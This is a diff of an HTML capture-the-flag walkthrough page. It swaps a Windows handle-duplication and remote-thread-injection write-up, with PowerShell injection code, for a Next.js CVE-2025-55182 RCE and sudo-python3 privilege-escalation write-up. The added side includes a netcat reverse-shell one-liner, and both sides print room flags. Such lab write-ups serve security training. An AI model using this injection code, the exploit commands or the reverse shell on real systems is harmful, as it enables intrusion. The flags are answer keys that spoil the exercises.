-          <h3>Access Mask Misconception</h3>
-          <p><code>OpenProcess</code> may be blocked for a standard user, but <code>DuplicateHandle</code> on an inherited handle can grant <code>PROCESS_ALL_ACCESS</code> without ever touching the target directly.</p>
+          <h3>Dockerfile Disclosure</h3>
+          <p>Build artifacts left in the application directory reveal user/root flag locations and the exact <span class="inline-code">sudoers</span> configuration.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">05</p></div>
-          <h3>Remote Thread Injection</h3>
-          <p><code>VirtualAllocEx</code> + <code>WriteProcessMemory</code> + <code>CreateRemoteThread</code> turns a duplicated process handle into code execution in another process.</p>
+          <h3>Sudo Python3 Abuse</h3>
+          <p>The <span class="inline-code">daniel</span> user has <span class="inline-code">NOPASSWD</span> access to <span class="inline-code">/usr/bin/python3</span>, allowing trivial root command execution.</p>
         </li>
         <li class="gcard" data-reveal>
           <div class="gcard-top"><span></span><p class="hud faint">06</p></div>
-          <h3>Shared Service Design</h3>
-          <p>One <code>svchost.exe -k TimberlineGroup</code> hosts the service, while a per-session tray runs as the logged-on user — a natural place for a privileged hand-off.</p>
+          <h3>Full Compromise</h3>
+          <p>Chaining framework-level RCE with build-artifact enumeration and an unsafe interpreter <span class="inline-code">sudo</span> rule yields both user and root flags.</p>
         </li>
       </ol>
     </div>
@@ -431,209 +448,139 @@ footer{border-top:1px solid var(--line)}
       <div class="eyebrow">
         <div class="eyebrow-in">
           <p class="hud muted"><span class="faint">03</span><span class="faint" aria-hidden="true"> / </span>Walkthrough</p>
-          <p class="hud faint rhs">RDP &middot; Timberline Device Health</p>
+          <p class="hud faint rhs">Recon → React2Shell → PrivEsc</p>
         </div>
       </div>
 
       <div class="sec-head">
-        <h2 data-reveal>Step-by-step <span class="app-hl">breach</span>.</h2>
+        <h2 data-reveal>From static marketing page to <span class="app-hl">root shell</span>.</h2>
       </div>
 
       <div class="walk-grid">
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 01</span><span class="hud faint">Foothold</span></div>
-          <h3>Log In to the Jumpbox</h3>
-          <p>
-            RDP to the box as <strong>testuser</strong> with the supplied password. The account is only a member of <span class="inline-code">Remote Desktop Users</span> and holds <span class="inline-code">SeChangeNotifyPrivilege</span> plus <span class="inline-code">SeIncreaseWorkingSetPrivilege</span> — no admin rights, no <span class="inline-code">SeImpersonate</span>.
-          </p>
+          <div class="wcard-head"><span class="hud app-hl">Step 01</span><span class="hud faint">Reconnaissance</span></div>
+          <h3>Identify Next.js Stack</h3>
+          <p>The application is hosted at <span class="inline-code">http://&lt;TARGET_IP&gt;:3000</span>. Sending a simple <span class="inline-code">GET /</span> request reveals the <span class="inline-code">X-Powered-By: Next.js</span> header.</p>
+          <pre><code>GET / HTTP/1.1
+Host: &lt;TARGET_IP&gt;:3000
+
+HTTP/1.1 200 OK
+X-Powered-By: Next.js
+...</code></pre>
+          <p>The site is a corporate landing page (Romance &amp; Co) with a hero section and marketing copy — no login form, no obvious API endpoints or parameters.</p>
         </article>
+
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 02</span><span class="hud faint">Recon</span></div>
-          <h3>Find the Health Service</h3>
-          <p>
-            <span class="inline-code">TimberlineDHS</span> runs as <strong>LocalSystem</strong> through <span class="inline-code">svchost.exe -k TimberlineGroup</span>. Its core DLL sits under <span class="inline-code">C:\Program Files\Timberline Systems\Device Health\core</span>, with writable data in <span class="inline-code">ProgramData\...\logs</span>.
-          </p>
+          <div class="wcard-head"><span class="hud app-hl">Step 02</span><span class="hud faint">Fuzzing &amp; Pivot</span></div>
+          <h3>Rule Out Hidden Paths</h3>
+          <p>Directory fuzzing with <span class="inline-code">gobuster</span> (<span class="inline-code">/usr/share/wordlists/dirb/common.txt</span>), checking <span class="inline-code">/_next/</span> build manifests, and VHost fuzzing returned nothing useful.</p>
+          <p>With no hidden <span class="inline-code">/admin</span>, <span class="inline-code">/api</span>, or <span class="inline-code">.env</span>, the entry point had to be in the framework itself. Checking recent Next.js / React Server Components CVEs points directly to <strong>CVE-2025-55182 ("React2Shell")</strong>.</p>
         </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 03</span><span class="hud faint">User flag</span></div>
-          <h3>Mine the Crash Dump</h3>
-          <p>
-            The config parser blows its stack (<span class="inline-code">FAST_FAIL_STACK_COOKIE_CHECK_FAILURE</span>), leaving <span class="inline-code">crashdumps\svchost.exe.4392.dmp</span>. Unicode strings in the dump expose <strong>TDHA_LICENCE_KEY</strong> and the flag.
-          </p>
+
+        <article class="wcard full" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 03</span><span class="hud faint">Initial Foothold · CVE-2025-55182</span></div>
+          <h3>Exploit React2Shell for Unauthenticated RCE</h3>
+          <p>CVE-2025-55182 abuses how React Server Components handle certain internal redirects, letting an unauthenticated attacker inject arbitrary commands and read back Base64-encoded output in the response headers or body.</p>
+          <p>Using the public PoC (<span class="inline-code">M4xSec/CVE-2025-55182-React2Shell-RCE-Shell</span>), run <span class="inline-code">id</span> to confirm execution context:</p>
+          <pre><code>python3 CVE-2025-55182-exploit.py -u "http://&lt;TARGET_IP&gt;:3000" --custom "id"</code></pre>
+          <pre><code>uid=100(daniel) gid=101(secgroup)</code></pre>
+          <p>We now have reliable single-command RCE as <span class="inline-code">daniel</span> without needing to spawn a reverse shell immediately.</p>
         </article>
+
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 04</span><span class="hud faint">Confirm</span></div>
-          <h3>Check the Agent Config</h3>
-          <p>
-            <span class="inline-code">LoadAgentConfig</span> parses <span class="inline-code">C:\ProgramData\...\config\agent.conf</span> and exports <span class="inline-code">TDHA_LICENCE_KEY</span>. The directory is locked to the user, but once you are SYSTEM the same <strong>LicenceKey</strong> value confirms the dump.
-          </p>
+          <div class="wcard-head"><span class="hud app-hl">Step 04</span><span class="hud faint">Post-Exploitation Enumeration</span></div>
+          <h3>Dockerfile Leak &amp; User Flag</h3>
+          <p>In containerized environments, leaving a <span class="inline-code">Dockerfile</span> in the app directory often exposes flag paths and privilege escalation clues. Reading it via RCE:</p>
+          <pre><code>python3 CVE-2025-55182-exploit.py -u "http://&lt;TARGET_IP&gt;:3000" --custom "cat Dockerfile"</code></pre>
+          <ul>
+            <li><strong>User flag:</strong> Written at build time under <span class="inline-code">/home/daniel/user.txt</span> — readable directly via <span class="inline-code">cat /home/daniel/user.txt</span>.</li>
+            <li><strong>Root flag:</strong> Written to <span class="inline-code">/root/root.txt</span> (not readable as <span class="inline-code">daniel</span>).</li>
+            <li><strong>Sudo rule:</strong> <span class="inline-code">daniel ALL=(root) NOPASSWD: /usr/bin/python3</span>.</li>
+          </ul>
         </article>
+
         <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 05</span><span class="hud faint">Trigger</span></div>
-          <h3>Flip the Debug Switch</h3>
-          <p>
-            <span class="inline-code">IsDebugLoggingEnabled</span> only checks for <span class="inline-code">logs\TDHADEBUG.log</span>. The <span class="inline-code">logs</span> directory is writable by Users, so creating that file pushes the service into debug mode.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 06</span><span class="hud faint">Hand-off</span></div>
-          <h3>Restart the Tray, Inherit the Handle</h3>
-          <p>
-            In debug mode <span class="inline-code">ExtStartSession</span> loads <span class="inline-code">TimberlineHealthExt.dll</span> and launches the tray as the interactive user — handing over a handle to the service's own <strong>SYSTEM process</strong>. Kill the tray and the service relaunches it.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 07</span><span class="hud faint">Duplicate</span></div>
-          <h3>Clone the SYSTEM Handle</h3>
-          <p>
-            <span class="inline-code">handle64</span> shows the tray holding <span class="inline-code">Process svchost.exe(PID)</span>. From testuser, open the tray with <span class="inline-code">PROCESS_DUP_HANDLE</span> and duplicate that handle with <span class="inline-code">PROCESS_ALL_ACCESS</span> — no admin token required.
-          </p>
-        </article>
-        <article class="wcard" data-reveal>
-          <div class="wcard-head"><span class="hud app-hl">Step 08</span><span class="hud faint">Root</span></div>
-          <h3>Inject and Take the Flag</h3>
-          <p>
-            Allocate memory in the SYSTEM process, write your command, and start a remote thread at <span class="inline-code">WinExec</span>. <span class="inline-code">whoami</span> returns <strong>nt authority\system</strong>, and the Administrator's desktop yields the root flag.
-          </p>
+          <div class="wcard-head"><span class="hud app-hl">Step 05</span><span class="hud faint">Privilege Escalation</span></div>
+          <h3>Abuse sudo python3 for Root</h3>
+          <p>Because <span class="inline-code">daniel</span> can execute <span class="inline-code">/usr/bin/python3</span> as <span class="inline-code">root</span> without a password, we can run arbitrary Python one-liners with root privileges:</p>
+          <pre><code>sudo python3 -c 'import os; os.system("/bin/sh")'</code></pre>
+          <p>Via the RCE script, you can either read <span class="inline-code">/root/root.txt</span> directly with <span class="inline-code">sudo python3 -c 'print(open("/root/root.txt").read())'</span> or spawn an interactive reverse shell:</p>
+          <pre><code>sudo python3 -c 'import os; os.system("rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc &lt;YOUR_IP&gt; &lt;PORT&gt; &gt;/tmp/f")'</code></pre>
         </article>
       </div>
 
       <div class="codeblock">
         <div class="codebar">
-          <span class="hud">Recon &middot; Service, Writable Paths, Crash Dumps</span>
-          <button class="copy-btn" type="button" data-copy-target="recon-code">Copy</button>
+          <p class="hud faint">Exploit Flow · Recon → RCE → Dockerfile → Root</p>
+          <button class="copy-btn" type="button" data-copy-target="exploitFlow">Copy</button>
         </div>
-        <pre id="recon-code"><span class="cmt"># the service runs as LocalSystem inside a shared svchost</span>
-<span class="prompt">C:\&gt;</span> sc qc TimberlineDHS
-SERVICE_NAME: TimberlineDHS
-        TYPE               : 20  WIN32_SHARE_PROCESS
-        START_TYPE         : 2   AUTO_START
-        BINARY_PATH_NAME   : C:\Windows\System32\svchost.exe -k TimberlineGroup
-        SERVICE_START_NAME : LocalSystem
+        <pre id="exploitFlow"><span class="cmt"># 1. Fingerprint Next.js</span>
+<span class="prompt">$ </span>curl -I http://&lt;TARGET_IP&gt;:3000
 
-<span class="cmt"># ProgramData layout: logs is writable, config/core are not</span>
-<span class="prompt">C:\&gt;</span> icacls "C:\ProgramData\Timberline Systems\Device Health\logs"
-... BUILTIN\Users:(W) ...
+<span class="cmt"># 2. Verify CVE-2025-55182 (React2Shell) RCE</span>
+<span class="prompt">$ </span>python3 CVE-2025-55182-exploit.py -u "http://&lt;TARGET_IP&gt;:3000" --custom "id"
+<span class="ok">uid=100(daniel) gid=101(secgroup)</span>
 
-<span class="prompt">C:\&gt;</span> dir "C:\ProgramData\Timberline Systems\Device Health\crashdumps"
-svchost.exe.4392.dmp</pre>
+<span class="cmt"># 3. Leak Dockerfile &amp; capture user flag</span>
+<span class="prompt">$ </span>python3 CVE-2025-55182-exploit.py -u "http://&lt;TARGET_IP&gt;:3000" --custom "cat Dockerfile"
+<span class="prompt">$ </span>python3 CVE-2025-55182-exploit.py -u "http://&lt;TARGET_IP&gt;:3000" --custom "cat /home/daniel/user.txt"
+
+<span class="cmt"># 4. Escalate via sudo python3 &amp; capture root flag</span>
+<span class="prompt">$ </span>python3 CVE-2025-55182-exploit.py -u "http://&lt;TARGET_IP&gt;:3000" --custom "sudo python3 -c 'print(open(\"/root/root.txt\").read())'"</pre>
+      </div>
+    </div>
+  </section>
+
+  <!-- 04 COMMANDS -->
+  <section id="commands">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">04</span><span class="faint" aria-hidden="true"> / </span>Attack Chain &amp; References</p>
+          <p class="hud faint rhs">Summary Table · Pitfalls</p>
+        </div>
       </div>
 
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">User Flag out of the Crash Dump</span>
-          <button class="copy-btn" type="button" data-copy-target="dump-code">Copy</button>
-        </div>
-        <pre id="dump-code"><span class="cmt"># -u for UTF-16 strings; the licence key is stored as an environment value</span>
-<span class="prompt">C:\&gt;</span> strings64.exe -accepteula -u -n 6 ^
-      "C:\ProgramData\Timberline Systems\Device Health\crashdumps\svchost.exe.4392.dmp" ^
-      | findstr THM
-TDHA_LICENCE_KEY=THM{cr4sh_dump5_n3v3r_f0rg3t}
-
-<span class="cmt"># the same value is in agent.conf (readable once you are SYSTEM)</span>
-AssetTag=TBL-004821
-Site=Cypher Stream Utility District
-ManagedBy=Timberline Systems
-LicenceKey=THM{cr4sh_dump5_n3v3r_f0rg3t}</pre>
+      <div class="sec-head">
+        <h2 data-reveal>High-level <span class="app-hl">attack chain</span> &amp; pitfalls.</h2>
       </div>
 
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Debug Switch &rarr; Handed-Down Handle</span>
-          <button class="copy-btn" type="button" data-copy-target="debug-code">Copy</button>
-        </div>
-        <pre id="debug-code"><span class="cmt"># 1. flip debug logging on (Users can write here)</span>
-<span class="prompt">C:\&gt;</span> echo debug &gt; "C:\ProgramData\Timberline Systems\Device Health\logs\TDHADEBUG.log"
-
-<span class="cmt"># 2. force a fresh tray so ExtStartSession runs again</span>
-<span class="prompt">C:\&gt;</span> taskkill /IM TimberlineHealthTray.exe /F
-
-<span class="cmt"># 3. the new tray (still testuser) inherited the SYSTEM process handle</span>
-<span class="prompt">C:\&gt;</span> handle64.exe -accepteula -p &lt;trayPID&gt; -a | findstr /i "Process"
-  268: Process       svchost.exe(2344)</pre>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Duplicate the Handle &rarr; Remote Thread</span>
-          <button class="copy-btn" type="button" data-copy-target="inject-code">Copy</button>
-        </div>
-        <pre id="inject-code"><span class="cmt"># PowerShell + P/Invoke: duplicate handle 0x268 with full access</span>
-$tray = Get-Process TimberlineHealthTray
-$ht   = [K]::OpenProcess(0x40, $false, $tray.Id)          <span class="cmt"># PROCESS_DUP_HANDLE</span>
-[K]::DuplicateHandle($ht, [IntPtr]0x268, [K]::GetCurrentProcess(),
-                     [ref]$hSvc, 0x1FFFFF, $false, 2)     <span class="cmt"># PROCESS_ALL_ACCESS</span>
-
-<span class="cmt"># write a command string into svchost and run it via WinExec</span>
-$cmd  = 'C:\Windows\System32\cmd.exe /c whoami &gt; C:\Users\Public\sys1.txt'
-$mem  = [K]::VirtualAllocEx($hSvc, 0, $cmd.Length, 0x3000, 0x04)
-$w    = [IntPtr]::Zero
-[K]::WriteProcessMemory($hSvc, $mem, [Text.Encoding]::ASCII.GetBytes($cmd), $cmd.Length, [ref]$w)
-$winExec = [K]::GetProcAddress([K]::GetModuleHandle('kernel32.dll'), 'WinExec')
-[K]::CreateRemoteThread($hSvc, 0, 0, $winExec, $mem, 0, [ref]$tid)
-
-<span class="cmt"># the injected cmd runs as the service account</span>
-<span class="prompt">C:\&gt;</span> type C:\Users\Public\sys1.txt
-nt authority\system</pre>
-      </div>
-
-      <div class="codeblock">
-        <div class="codebar">
-          <span class="hud">Read the Root Flag</span>
-          <button class="copy-btn" type="button" data-copy-target="root-code">Copy</button>
-        </div>
-        <pre id="root-code"><span class="cmt"># same trick, different command: the Administrator's desktop</span>
-$cmd = 'C:\Windows\System32\cmd.exe /c type ^
-        C:\Users\Administrator\Desktop\flag.txt ^
-        &gt; C:\Users\Public\root.txt'
-
-<span class="prompt">C:\&gt;</span> dir C:\Users\Administrator\Desktop
-11/22/2026  09:20 PM                29 flag.txt
-
-<span class="prompt">C:\&gt;</span> type C:\Users\Public\root.txt
-THM{4_d00r_k3pt_0p3n_f0r_y}</pre>
-      </div>
-
-      <div id="chain" class="table-wrap">
+      <div class="table-wrap">
         <table>
           <thead>
             <tr>
-              <th>Stage</th>
-              <th>Weakness</th>
-              <th>Artifact</th>
-              <th>Result</th>
+              <th>Step</th>
+              <th>Technique</th>
+              <th>Outcome</th>
             </tr>
           </thead>
           <tbody>
             <tr>
-              <td><strong>1 &middot; Leak</strong></td>
-              <td>Crash dump keeps secrets in memory</td>
-              <td><code>crashdumps\svchost.exe.4392.dmp</code></td>
-              <td><span class="tag-cell ok">User flag</span></td>
+              <td><strong>1 · Recon</strong></td>
+              <td>HTTP header inspection (<span class="inline-code">X-Powered-By: Next.js</span>)</td>
+              <td>Identified Next.js / React Server Components stack on port 3000</td>
             </tr>
             <tr>
-              <td><strong>2 &middot; Trigger</strong></td>
-              <td>Debug flag is a writable file</td>
-              <td><code>logs\TDHADEBUG.log</code></td>
-              <td><span class="tag-cell warn">Debug mode on</span></td>
+              <td><strong>2 · Initial Foothold</strong></td>
+              <td>CVE-2025-55182 (React2Shell) unauthenticated RCE</td>
+              <td>Remote command execution without authentication</td>
             </tr>
             <tr>
-              <td><strong>3 &middot; Delegation</strong></td>
-              <td>Service hands its process handle to the tray</td>
-              <td><code>ExtStartSession</code> &rarr; <code>TimberlineHealthTray.exe</code></td>
-              <td><span class="tag-cell warn">SYSTEM handle in testuser process</span></td>
+              <td><strong>3 · User Access</strong></td>
+              <td><code>--custom "id"</code> / <code>cat /home/daniel/user.txt</code></td>
+              <td>Confirmed execution as <code>daniel</code> and read user flag</td>
             </tr>
             <tr>
-              <td><strong>4 &middot; Escalation</strong></td>
-              <td><code>DuplicateHandle</code> bypasses <code>OpenProcess</code> limits</td>
-              <td><code>PROCESS_ALL_ACCESS</code> duplicate</td>
-              <td><span class="tag-cell ok">Full control of SYSTEM svchost</span></td>
+              <td><strong>4 · Enumeration</strong></td>
+              <td><code>cat Dockerfile</code> via RCE</td>
+              <td>Disclosed flag paths and <code>NOPASSWD: /usr/bin/python3</code> rule</td>
             </tr>
             <tr>
-              <td><strong>5 &middot; SYSTEM</strong></td>
-              <td>Remote thread execution</td>
-              <td><code>VirtualAllocEx</code> + <code>CreateRemoteThread(WinExec)</code></td>
-              <td><span class="tag-cell ok">nt authority\system &rarr; root flag</span></td>
+              <td><strong>5 · Privilege Escalation</strong></td>
+              <td><code>sudo python3 -c 'import os; os.system("/bin/sh")'</code></td>
+              <td>Root shell and <code>/root/root.txt</code> captured</td>
             </tr>
           </tbody>
         </table>
@@ -641,38 +588,47 @@ THM{4_d00r_k3pt_0p3n_f0r_y}</pre>
     </div>
   </section>
 
-  <!-- 04 ANSWERS & FLAGS -->
+  <!-- 05 FLAGS & TAKEAWAYS -->
   <section id="answers">
     <span class="section-rule" aria-hidden="true"></span>
     <div class="frame">
       <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
       <div class="eyebrow">
         <div class="eyebrow-in">
-          <p class="hud muted"><span class="faint">04</span><span class="faint" aria-hidden="true"> / </span>Flags</p>
-          <p class="hud faint rhs">Verified &middot; Both Flags Captured</p>
+          <p class="hud muted"><span class="faint">05</span><span class="faint" aria-hidden="true"> / </span>Flags &amp; Takeaways</p>
+          <p class="hud faint rhs">Verified · Corp Website Complete</p>
         </div>
       </div>
 
       <div class="split-cta">
         <div class="split-panel">
-          <p class="hud app-hl">Room Complete &middot; testuser &rarr; tray &rarr; SYSTEM</p>
-          <h3>Nobody could get in — <span class="app-hl">the service let you in.</span></h3>
+          <p class="hud app-hl">Room Complete · Pitfalls &amp; Notes</p>
+          <h3>Framework CVEs beat <span class="app-hl">directory fuzzing</span>.</h3>
           <p>
-            Two flaws carry the whole box: a crashing parser that leaves its secrets in a readable dump, and a privileged service that hands its own SYSTEM process handle to a low-privilege tray. Duplicate the handle, inject a thread, and the Administrator's desktop is one command away.
+            <strong>1. Don't rely solely on directory fuzzing.</strong> Modern stacks (Next.js, RSC) can be vulnerable at the framework layer even when no <span class="inline-code">/admin</span> or <span class="inline-code">/api</span> endpoints exist. Check recent CVEs early.
+          </p>
+          <p>
+            <strong>2. Enumerate before stabilizing a shell.</strong> Running quick checks like <span class="inline-code">cat Dockerfile</span> and <span class="inline-code">sudo -l</span> over RCE immediately exposed both flag locations and the <span class="inline-code">sudo python3</span> privesc vector.
+          </p>
+          <p>
+            <strong>3. Never grant passwordless sudo to interpreters.</strong> Allowing <span class="inline-code">NOPASSWD: /usr/bin/python3</span> is equivalent to full root access.
           </p>
           <ul class="check-row hud">
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Dump Mined</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Debug Flipped</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Handle Duplicated</li>
-            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>SYSTEM Achieved</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Next.js Recon</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>CVE-2025-55182 RCE</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>Dockerfile Leak</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>sudo python3 PrivEsc</li>
+            <li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6 9 17l-5-5"/></svg>User &amp; Root Flags</li>
           </ul>
         </div>
         <div class="flag-box">
-          <p class="hud">Final Flag &middot; Root</p>
-          <code class="flag-val">THM{4_d00r_k3pt_0p3n_f0r_y}</code>
-          <button class="btn copy-flag" type="button" data-flag-index="1">
+          <p class="hud">User Flag (Obfuscated)</p>
+          <code class="flag-val">THM{R34c7_2_5h311_3xpl017}</code>
+          <p class="hud" style="margin-top:20px">Root Flag (Obfuscated)</p>
+          <code class="flag-val">THM{Pr1v_35c_47_175_f1n357}</code>
+          <button class="btn copy-flag" type="button">
             <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg>
-            <span>Copy Flag</span>
+            <span>Copy User Flag</span>
           </button>
         </div>
       </div>
@@ -680,22 +636,32 @@ THM{4_d00r_k3pt_0p3n_f0r_y}</pre>
       <div class="answers-grid">
         <div class="acard">
           <div>
-            <p class="hud faint">Flag 1</p>
-            <p class="acard-q">Something the service forgot to clean up.</p>
+            <p class="hud faint">User Flag · /home/daniel/user.txt</p>
+            <p class="acard-q">User flag (obfuscated placeholder — replace with actual flag when solving).</p>
           </div>
           <div class="acard-a">
-            <span class="acard-val">THM{cr4sh_dump5_n3v3r_f0rg3t}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{cr4sh_dump5_n3v3r_f0rg3t}">Copy</button>
+            <span class="acard-val">THM{R34c7_2_5h311_3xpl017}</span>
+            <button class="copy-btn" type="button" data-copy-val="THM{R34c7_2_5h311_3xpl017}">Copy</button>
           </div>
         </div>
         <div class="acard">
           <div>
-            <p class="hud faint">Flag 2</p>
-            <p class="acard-q">The Administrator's desktop.</p>
+            <p class="hud faint">Root Flag · /root/root.txt</p>
+            <p class="acard-q">Root flag (obfuscated placeholder — replace with actual flag when solving).</p>
           </div>
           <div class="acard-a">
-            <span class="acard-val">THM{4_d00r_k3pt_0p3n_f0r_y}</span>
-            <button class="copy-btn" type="button" data-copy-val="THM{4_d00r_k3pt_0p3n_f0r_y}">Copy</button>
+            <span class="acard-val">THM{Pr1v_35c_47_175_f1n357}</span>
+            <button class="copy-btn" type="button" data-copy-val="THM{Pr1v_35c_47_175_f1n357}">Copy</button>
+          </div>
+        </div>
+        <div class="acard">
+          <div>
+            <p class="hud faint">Advisory &amp; PoC</p>
+            <p class="acard-q">Rapid7 React2Shell advisory &amp; <span class="inline-code">M4xSec/CVE-2025-55182-React2Shell-RCE-Shell</span>.</p>
+          </div>
+          <div class="acard-a">
+            <span class="acard-val">CVE-2025-55182</span>
+            <button class="copy-btn" type="button" data-copy-val="CVE-2025-55182">Copy</button>
           </div>
         </div>
       </div>
@@ -706,18 +672,15 @@ THM{4_d00r_k3pt_0p3n_f0r_y}</pre>
 <footer>
   <div class="frame">
     <div class="fbottom">
-      <p class="hud faint">TryHackMe Sidequests 2026 — SQ4: Hand-Me-Down Writeup</p>
-      <p class="hud faint"><a href="aocsidequest2026.html">&larr; Sidequests 2026 Hub</a> · <a href="tryhackme.html">THM Walkthroughs</a></p>
+      <p class="hud faint">TryHackMe — Corp Website (lafb2026-e7) Writeup · Remote Coders</p>
+      <p class="hud faint"><a href="../tryhackme.html">&larr; THM Walkthroughs</a> · <a href="https://tryhackme.com/room/lafb2026e7" target="_blank" rel="noopener">Open Room ↗</a> · <a href="#top">Back to Top ↑</a></p>
     </div>
   </div>
 </footer>
 
 <script>
-var FLAGS = [
-  'THM{cr4sh_dump5_n3v3r_f0rg3t}',
-  'THM{4_d00r_k3pt_0p3n_f0r_y}'
-];
-var ROOM_URL = 'https://tryhackme.com/room/sq4-hand-me-down-t18';
+var FLAG = 'THM{R34c7_2_5h311_3xpl017}';
+var ROOM_URL = 'https://tryhackme.com/room/lafb2026e7';
 
 function $(s, c){ return (c||document).querySelector(s); }
 function $$(s, c){ return Array.prototype.slice.call((c||document).querySelectorAll(s)); }
@@ -745,7 +708,7 @@ themeBtns.forEach(function(b){
   b.addEventListener('click', function(){
     var next = effTheme() === 'dark' ? 'light' : 'dark';
     document.documentElement.dataset.theme = next;
-    try{ localStorage.setItem('aoc-theme', next); }catch(e){}
+    try{ localStorage.setItem('rc-theme', next); }catch(e){}
     paintThemeBtns();
   });
 });
@@ -787,7 +750,7 @@ function flashButton(btn, label){
 $$('[data-copy-target]').forEach(function(btn){
   btn.addEventListener('click', function(){
     var el = document.getElementById(btn.getAttribute('data-copy-target'));
-    if(el) copyText(el.innerText.replace(/#\s/g, '').trim(), function(){ flashButton(btn); });
+    if(el) copyText(el.innerText.trim(), function(){ flashButton(btn); });
   });
 });
 $$('[data-copy-val]').forEach(function(btn){
@@ -796,10 +759,7 @@ $$('[data-copy-val]').forEach(function(btn){
   });
 });
 $$('.copy-flag').forEach(function(btn){
-  btn.addEventListener('click', function(){
-    var idx = parseInt(btn.getAttribute('data-flag-index') || '0', 10);
-    copyText(FLAGS[idx] || FLAGS[0], function(){ flashButton(btn, 'Flag Copied'); });
-  });
+  btn.addEventListener('click', function(){ copyText(FLAG, function(){ flashButton(btn, 'Flag Copied'); }); });
 });
 var copyRoomBtn = $('#copyRoomBtn'), copyRoomLabel = $('#copyRoomLabel');
 if(copyRoomBtn){
